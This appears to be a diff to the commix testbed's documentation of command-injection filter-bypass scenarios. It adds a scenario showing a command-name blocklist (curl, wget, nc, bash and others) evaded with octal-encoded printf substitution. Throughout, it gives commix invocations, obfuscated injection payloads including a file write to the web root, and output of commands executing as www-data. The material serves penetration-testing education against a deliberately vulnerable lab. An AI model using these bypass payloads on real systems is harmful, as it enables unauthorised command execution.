@@ -27,6 +27,7 @@ These scenarios help demonstrate how Commix's payload crafting, tampering techni
 | 11 | [simple_start_alphanum.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/simple_start_alphanum.php) | Requires input to start with a letter or number; nothing after that is checked |
 | 12 | [multiple_os_commands_blacklisting.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/multiple_os_commands_blacklisting.php) | Detects and blocks known command names often used in exploits |
 | 13 | [no_dash.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/no_dash.php) | Rejects a bare hyphen, meant to stop flag injection - every separator and substitution syntax still passes |
+| 14 | [command_name_blacklist.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/command_name_blacklist.php) | Blocks a list of command names as whole words, run through the target's default (non-`bash`) shell |
 
 
 ## Contents
@@ -44,6 +45,7 @@ These scenarios help demonstrate how Commix's payload crafting, tampering techni
 - [11. simple_start_alphanum.php](#11-simple_start_alphanumphp)
 - [12. multiple_os_commands_blacklisting.php](#12-multiple_os_commands_blacklistingphp)
 - [13. no_dash.php](#13-no_dashphp)
+- [14. command_name_blacklist.php](#14-command_name_blacklistphp)
 
 ---
 
@@ -65,7 +67,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/lax_domain_name.
 --suffix="d.e.f"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point.
+**PoC:** The POST `addr` parameter is the injection point.
 Running the command above with `--os-cmd="id"` appended confirms exploitation - note that the
 `--suffix`-only form shown in older versions of this example no longer identifies the injection point
 against the current heuristics, since the built-in random prefix has no dot for `^\w+\.` to match.
@@ -112,7 +114,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/nested_quotes.ph
 --level=3
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, commix confirms
 the parameter is injectable via all four techniques:
 
@@ -157,7 +159,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/no_space.php" \
 --tamper="space2ifs"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, commix confirms
 the results-based, time-based, and file-based techniques (boolean-based does not confirm here):
 
@@ -198,7 +200,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/no_space_no_colo
 --tamper="space2htab"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, commix confirms
 the parameter is injectable via all four techniques - the `space2htab` tamper's literal tab/newline
 characters satisfy the separator requirement without needing colon, pipe, or ampersand:
@@ -244,7 +246,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/no_space_no_colo
 --tamper="space2htab"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, only the
 file-based technique confirms here, since results-based/boolean-based/time-based all rely on `$` in
 their own confirmation payloads, which this filter blocks:
@@ -278,7 +280,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/no_colon_no_pipe
 --tamper="space2htab"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, only the
 file-based technique confirms here, for the same reason as scenario 5 - the other techniques'
 confirmation payloads need `$`, which this filter blocks:
@@ -312,7 +314,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/no_white_chars.p
 --tamper="space2ifs"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, commix confirms
 the results-based, time-based, and file-based techniques (boolean-based does not confirm here):
 
@@ -353,7 +355,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/no_white_chars_s
 --tamper="space2ifs"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, commix confirms
 the results-based, time-based, and file-based techniques (boolean-based does not confirm here):
 
@@ -394,7 +396,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/no_white_chars_s
 --tamper="space2ifs"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, only the
 results-based technique confirms here (boolean-based, time-based, and file-based do not):
 
@@ -426,7 +428,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/simple_stop_alph
 --data="addr=127.0.0.1"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, commix confirms
 the results-based, boolean-based, and file-based techniques (time-based does not confirm here):
 
@@ -469,7 +471,7 @@ python commix.py --url="http://commix-testbed/scenarios/filters/simple_start_alp
 --data="addr=127.0.0.1"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, commix confirms
 the parameter is injectable via all four techniques:
 
@@ -539,7 +541,7 @@ Parameter: addr (POST)
 Execution output: 'Linux'
 ```
 
-**PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
+**PoC:** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, commix confirms
 the parameter is injectable via all four techniques:
 
@@ -566,4 +568,33 @@ Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell type: 'POSIX'
 [23:00:24] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+---
+
+#### 14. [command_name_blacklist.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/command_name_blacklist.php)  
+A dozen common shell/recon command names (`cat`, `ls`, `wget`, `curl`, `nc`, `bash`, `python`, `perl`, `chmod`, `base64`, `id`, `whoami`, `uname`, `echo`, `sleep`) are blocked as whole words, case-insensitively - the list names programs, not syntax, so every separator, quote and `$(...)` itself still passes through untouched. Nothing here names a particular shell, so PHP's `exec()` reaches its own default, which on this (and most Debian/Ubuntu) targets is `dash`, not `bash`. `ansiquote`/`ansiquoteoctal` rewrite a command name as ANSI-C quoted hex/octal (`$'\143\141\164'`), which is `bash`/`ksh`/`zsh` syntax - used as a command name under `dash` it fails outright ("not found") rather than expanding. `printfoctal` rewrites the same names as a command substitution around `printf`'s own octal escapes (`$(printf '\143\141\164')`) instead, which is plain POSIX and reaches every blacklisted name commix's own payloads need, including `echo` and `sleep` - the one word nothing here hides it behind is `printf` itself, simply never listed.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/filters/command_name_blacklist.php" --data="addr=127.0.0.1" --tamper="printfoctal"
+```
+
+**PoC:**
+
+```text
+Identified the following injection point(s) with a total of 67 HTTP(S) requests:
+Parameter: addr (POST)
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: $(printf '\102\121\115');$(printf '\145\143\150\157') $(printf '\115\130\120\122\116\126')$((24+57))$($(printf '\145\143\150\157') $(printf '\115\130\120\122\116\126'))$(printf '\115\130\120\122\116\126');
+
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: $(printf '\102\121\115');ZLO=$($(printf '\145\143\150\157') $(printf '\110\131\107\101\130\127'));ZLO1=${#ZLO};$(printf '\163\154\145\145\160') $((5*(6==$ZLO1)));
+
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: $(printf '\102\121\115');$(printf '\145\143\150\157') $(printf '\120\111\102\107\120\130') >$(printf '\057\166\141\162\057\167\167\167\057\150\164\155\154\057\120\111\102\107\120\130\056\164\170\164');
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell type: 'POSIX'
 ```
